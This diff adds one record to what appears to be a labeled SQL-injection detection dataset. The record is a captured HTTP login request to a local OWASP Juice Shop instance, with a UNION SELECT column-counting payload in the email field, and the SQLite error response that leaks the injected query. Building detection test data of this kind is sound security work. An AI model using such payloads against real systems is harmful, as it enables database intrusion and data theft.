@@ -1,0 +1,122 @@
+{
+  "id": "R3-SQLI-04",
+  "family": "sql_injection",
+  "label": "vulnerable",
+  "reference": "https://github.com/juice-shop/juice-shop/blob/master/data/static/challenges.yml",
+  "description": "ephemeralAccountantChallenge: bước dò số cột. UNION ba cột trong trường email làm SQLite trả 500 kèm 'SELECTs to the left and right of UNION do not have the same number of result columns'.",
+  "transaction": {
+    "request": {
+      "method": "POST",
+      "url": "http://127.0.0.1:3000/rest/user/login",
+      "headers": {
+        "Host": "127.0.0.1:3000",
+        "User-Agent": "Mozilla/5.0 (X11; Linux x86_64)",
+        "Accept-Encoding": "identity",
+        "Accept": "application/json",
+        "Connection": "keep-alive",
+        "Content-Type": "application/json",
+        "Content-Length": "52"
+      },
+      "header_entries": [
+        {
+          "name": "Host",
+          "value": "127.0.0.1:3000"
+        },
+        {
+          "name": "User-Agent",
+          "value": "Mozilla/5.0 (X11; Linux x86_64)"
+        },
+        {
+          "name": "Accept-Encoding",
+          "value": "identity"
+        },
+        {
+          "name": "Accept",
+          "value": "application/json"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Content-Type",
+          "value": "application/json"
+        },
+        {
+          "name": "Content-Length",
+          "value": "52"
+        }
+      ],
+      "body": "{\"email\": \"' UNION SELECT 1,2,3--\", \"password\": \"x\"}",
+      "parameters": {}
+    },
+    "response": {
+      "status_code": 500,
+      "headers": {
+        "Access-Control-Allow-Origin": "*",
+        "X-Content-Type-Options": "nosniff",
+        "X-Frame-Options": "SAMEORIGIN",
+        "Feature-Policy": "payment 'self'",
+        "X-Recruiting": "/#/jobs",
+        "Content-Type": "application/json; charset=utf-8",
+        "Vary": "Accept-Encoding",
+        "Date": "Mon, 07 Dec 2026 03:12:20 GMT",
+        "Connection": "keep-alive",
+        "Keep-Alive": "timeout=5"
+      },
+      "header_entries": [
+        {
+          "name": "Access-Control-Allow-Origin",
+          "value": "*"
+        },
+        {
+          "name": "X-Content-Type-Options",
+          "value": "nosniff"
+        },
+        {
+          "name": "X-Frame-Options",
+          "value": "SAMEORIGIN"
+        },
+        {
+          "name": "Feature-Policy",
+          "value": "payment 'self'"
+        },
+        {
+          "name": "X-Recruiting",
+          "value": "/#/jobs"
+        },
+        {
+          "name": "Content-Type",
+          "value": "application/json; charset=utf-8"
+        },
+        {
+          "name": "Vary",
+          "value": "Accept-Encoding"
+        },
+        {
+          "name": "Date",
+          "value": "Mon, 07 Dec 2026 03:12:20 GMT"
+        },
+        {
+          "name": "Connection",
+          "value": "keep-alive"
+        },
+        {
+          "name": "Keep-Alive",
+          "value": "timeout=5"
+        }
+      ],
+      "body": "{\n  \"error\": {\n    \"message\": \"SQLITE_ERROR: SELECTs to the left and right of UNION do not have the same number of result columns\",\n    \"stack\": \"Error\\n    at Database.<anonymous> (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:185:27)\\n    at /juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:50\\n    at new Promise (<anonymous>)\\n    at Query.run (/juice-shop/node_modules/sequelize/lib/dialects/sqlite/query.js:183:12)\\n    at /juice-shop/node_modules/sequelize/lib/sequelize.js:315:28\\n    at process.processTicksAndRejections (node:internal/process/task_queues:104:5)\",\n    \"name\": \"SequelizeDatabaseError\",\n    \"parent\": {\n      \"errno\": 1,\n      \"code\": \"SQLITE_ERROR\",\n      \"sql\": \"SELECT * FROM Users WHERE email = '' UNION SELECT 1,2,3--' AND password = '9dd4e461268c8034f5c8564e155c67a6' AND deletedAt IS NULL\"\n    },\n    \"original\": {\n      \"errno\": 1,\n      \"code\": \"SQLITE_ERROR\",\n      \"sql\": \"SELECT * FROM Users WHERE email = '' UNION SELECT 1,2,3--' AND password = '9dd4e461268c8034f5c8564e155c67a6' AND deletedAt IS NULL\"\n    },\n    \"sql\": \"SELECT * FROM Users WHERE email = '' UNION SELECT 1,2,3--' AND password = '9dd4e461268c8034f5c8564e155c67a6' AND deletedAt IS NULL\",\n    \"parameters\": {}\n  }\n}",
+      "response_time_ms": null,
+      "time_to_first_byte_ms": null,
+      "request_sent_at": null,
+      "response_time_source": null
+    }
+  },
+  "expected": [
+    "SQL Injection (error-based indicator)"
+  ],
+  "dataset": "juice_shop",
+  "captured_at": "2026-12-07T10:12:20.231355+07:00",
+  "collected_by": "Đặng Đức Tài (thu bằng Claude Code)"
+}
